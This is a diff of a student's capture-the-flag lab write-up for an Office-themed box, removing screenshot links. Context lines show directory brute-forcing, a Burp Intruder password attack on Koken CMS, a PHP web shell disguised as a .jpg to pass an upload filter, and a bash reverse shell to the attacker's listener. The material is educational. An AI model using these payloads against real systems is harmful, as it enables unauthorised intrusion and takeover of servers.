@@ -1,12 +1,14 @@
 **Name:** AINSYA BATRISYA BINTI ABDULLAH
 **ID:** 52215125921
 **Flags:** 8 total
+
+
 ## 📁 Repo Structure
 
 ```
 lab6-writeup/
 ├── README.md
-└── images/        (122 screenshots, numbered to match each step below)
+└── images/        (99 screenshots, numbered to match each step below)
 ```
 
 ---
@@ -46,7 +48,6 @@ Open ports/services:
 http://192.168.29.86
 ```
 
-![Navigating to the target](images/03a-browser-navigate.png)
 ![Dunder Mifflin "Under Construction" page](images/03-webpage-port80.png)
 
 **View Page Source**, looking for anything hidden in the HTML:
@@ -97,8 +98,6 @@ gobuster dir -u http://192.168.29.86:65533 -w /usr/share/wordlists/dirbuster/dir
 http://192.168.29.86:65533/secret
 ```
 
-![Navigating to /secret](images/09b-browser-secret-url.png)
-
 **Flag 2** found:
 
 ![Flag 2 — Schrute Buck](images/10-flag2.png)
@@ -127,7 +126,6 @@ gobuster dir -u http://192.168.29.86:80 -w /usr/share/wordlists/dirbuster/direct
 
 #### `/staffblog`
 
-![Navigating to /staffblog](images/14a-staffblog-navigate.png)
 ![Index of /staffblog — CreedThoughts.doc](images/14-staffblog-page.png)
 
 Download and inspect the document:
@@ -166,8 +164,6 @@ Scrolling further down the document reveals **Flag 3** and an important reminder
 cd ~/Downloads
 ls
 ```
-
-![Downloads listing with nick.pcap](images/17b-downloads-nick-pcap.png)
 
 ```bash
 file nick.pcap
@@ -285,8 +281,6 @@ Searching for Angela's cat names (a running joke from *The Office*):
 nano cat.txt
 ```
 
-![Typing the cat names into a wordlist](images/28b-nano-cat-txt.png)
-
 ```bash
 cat cat.txt
 ```
@@ -312,12 +306,9 @@ Configure Firefox to proxy through Burp:
 http://192.168.29.86:18888/admin
 ```
 
-![Navigating to the Koken admin login](images/33-koken-admin-navigate.png)
 ![Koken login page](images/34-koken-login-page.png)
 
 Submit Angela's email with any password to capture the request:
-
-![Submitting a test login](images/34b-koken-login-attempt.png)
 
 In Burp, right-click the captured request → **Send to Intruder**:
 
@@ -330,7 +321,6 @@ Mark only the password value as the payload position:
 
 Load `cat.txt` as the payload list:
 
-![Payloads tab — loading cat.txt](images/37-burp-payloads-list.png)
 ![Intruder fully configured](images/37b-burp-intruder-full-window.png)
 
 Start the attack — one request returns a different status/length, revealing the correct password:
@@ -350,9 +340,6 @@ Log in to Koken CMS:
 
 Revisit the public site to check the CMS version:
 
-![Revisiting port 18888](images/42-port18888-revisit.png)
-![Dunder Mifflin public page](images/42b-dundermifflin-page.png)
-
 **View Page Source** reveals the Koken version:
 
 ![Page source — Koken 0.22.24](images/43-page-source-koken-version.png)
@@ -368,8 +355,6 @@ searchsploit koken
 ```bash
 searchsploit -m 48706
 ```
-
-![Copying the exploit PoC locally](images/44b-searchsploit-copy.png)
 
 ```bash
 nano 48706.txt
@@ -387,7 +372,6 @@ nano image.php
 <?php system($_GET['cmd']); ?>
 ```
 
-![Creating image.php](images/49-nano-image-php.png)
 ![PHP payload content](images/49b-image-php-content.png)
 
 Rename it to bypass Koken's image-only upload filter:
@@ -397,13 +381,11 @@ mv image.php image.php.jpg
 ```
 
 ![Renaming to image.php.jpg](images/50-rename-image-php-jpg.png)
-![Full Downloads listing](images/50b-downloads-full-listing.png)
 
 ### Prepare the Reverse Shell Payload
 
 Reference a reverse shell one-liner:
 
-![Searching for a reverse shell cheat sheet](images/51-reverse-shell-cheatsheet-search.png)
 ![Bash reverse shell one-liner](images/51b-bash-reverseshell-oneliner.png)
 
 Start a listener:
@@ -426,12 +408,6 @@ shell_exec("bash -c 'bash -i >& /dev/tcp/192.168.29.205/5555 0>&1'");
 
 ### Set Up Burp Intercept (again) for the Upload
 
-![Searching for Burp Suite in the taskbar](images/46a-search-burpsuite-taskbar.png)
-![Launching Burp Suite](images/46-burpsuite-launch-2.png)
-![Firefox menu](images/47-firefox-menu.png)
-![Firefox network settings](images/47b-firefox-network-settings.png)
-![Manual proxy configuration](images/48-firefox-proxy-settings.png)
-
 ### Upload via Koken CMS
 
 ![Koken "Import content" dialog](images/54-koken-import-modal.png)
@@ -442,7 +418,6 @@ shell_exec("bash -c 'bash -i >& /dev/tcp/192.168.29.205/5555 0>&1'");
 With intercept on, catch the upload POST request:
 
 ![Intercepted POST /api.php?/content request](images/55-burp-intercept-upload-request.png)
-![Request headers (Pretty view)](images/55b-burp-request-headers.png)
 ![Multipart chunk / content-disposition](images/56-burp-request-chunk.png)
 
 Find the filename field and change it:
@@ -498,7 +473,6 @@ ls -alh
 ```
 
 ![Enumerating /opt and /var](images/62-local-enum-opt-var.png)
-![/var listing continued → cd backups](images/62b-var-ls-backups.png)
 
 ```bash
 cd /var/backups
@@ -512,8 +486,6 @@ cd /var
 ls -alh
 cd www
 ```
-
-![Back to /var, heading into /var/www](images/63b-var-cd-www.png)
 
 ```bash
 ls -alh
@@ -554,7 +526,6 @@ wget http://192.168.29.86/_hint_/knockknock3.jpg
 ```
 
 ![wget knockknock1.jpg](images/67-wget-knockknock1.png)
-![wget knockknock2.jpg](images/67b-wget-knockknock2.png)
 ![wget knockknock3.jpg](images/67c-wget-knockknock3.png)
 
 Inspect EXIF metadata (e.g. with `exiftool`):
@@ -734,4 +705,3 @@ cat /root/flag.txt
 - ssh2john + John the Ripper
 - MySQL client
 - catdoc, exiftool, wget
-
